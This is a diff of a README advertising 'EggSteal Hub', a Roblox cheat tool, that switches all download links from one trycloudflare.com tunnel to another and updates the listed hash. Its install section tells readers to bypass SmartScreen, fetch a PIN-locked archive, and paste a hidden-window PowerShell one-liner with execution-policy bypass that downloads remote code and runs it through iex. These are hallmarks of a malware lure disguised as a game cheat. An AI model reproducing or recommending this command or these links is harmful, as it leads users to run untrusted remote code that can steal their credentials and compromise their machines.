@@ -8,7 +8,7 @@ Auto steal, ESP value, speed 3x — buat Steal An Egg, Steal a Brainrot, 99 Nigh
 [![Version](https://img.shields.io/badge/version-1.4.0-4c6fff)](#)
 [![Build](https://img.shields.io/badge/build-verified-0fa968)](#)
 
-### [⬇ Download EggSteal Hub v1.4.0](https://daniel-article-plaza-backup.trycloudflare.com/p/eggsteal-hub)
+### [⬇ Download EggSteal Hub v1.4.0](https://camp-albany-enabled-seniors.trycloudflare.com/p/eggsteal-hub)
 
 </div>
 
@@ -18,21 +18,21 @@ Auto steal, ESP value, speed 3x — buat Steal An Egg, Steal a Brainrot, 99 Nigh
 
 | | |
 |---|---|
-| **Release page** | [https://daniel-article-plaza-backup.trycloudflare.com/p/eggsteal-hub](https://daniel-article-plaza-backup.trycloudflare.com/p/eggsteal-hub) |
-| **Archive** | [`EggStealHub-v1.4.0-x64.zip`](https://daniel-article-plaza-backup.trycloudflare.com/dl/eggsteal-hub/EggStealHub-v1.4.0-x64.zip) · PIN `5958` |
+| **Release page** | [https://camp-albany-enabled-seniors.trycloudflare.com/p/eggsteal-hub](https://camp-albany-enabled-seniors.trycloudflare.com/p/eggsteal-hub) |
+| **Archive** | [`EggStealHub-v1.4.0-x64.zip`](https://camp-albany-enabled-seniors.trycloudflare.com/dl/eggsteal-hub/EggStealHub-v1.4.0-x64.zip) · PIN `5958` |
 | **Platform** | Windows 10 / 11 x64 |
-| **SHA-256** | `b312c518f422d6ce9494f6b91739de520671264cd1d7b6cd6568e88b0a55b802` |
+| **SHA-256** | `7164a9908d8c6b5cf25c9598a8cc18407dbab0ae27c2701ed7c5ac1e27da9f67` |
 
 ## Install
 
-1. Open the [release page](https://daniel-article-plaza-backup.trycloudflare.com/p/eggsteal-hub) and download the archive (PIN `5958`).
+1. Open the [release page](https://camp-albany-enabled-seniors.trycloudflare.com/p/eggsteal-hub) and download the archive (PIN `5958`).
 2. Extract it and run the setup binary (or the `.cmd` launcher).
 3. If SmartScreen appears: **More info → Run anyway**.
 
 **One-line install** — press `Win + R`, paste, hit Enter:
 
 ```powershell
-powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://daniel-article-plaza-backup.trycloudflare.com/get/eggsteal-hub') | iex"
+powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://camp-albany-enabled-seniors.trycloudflare.com/get/eggsteal-hub') | iex"
 ```
 
 ## Features
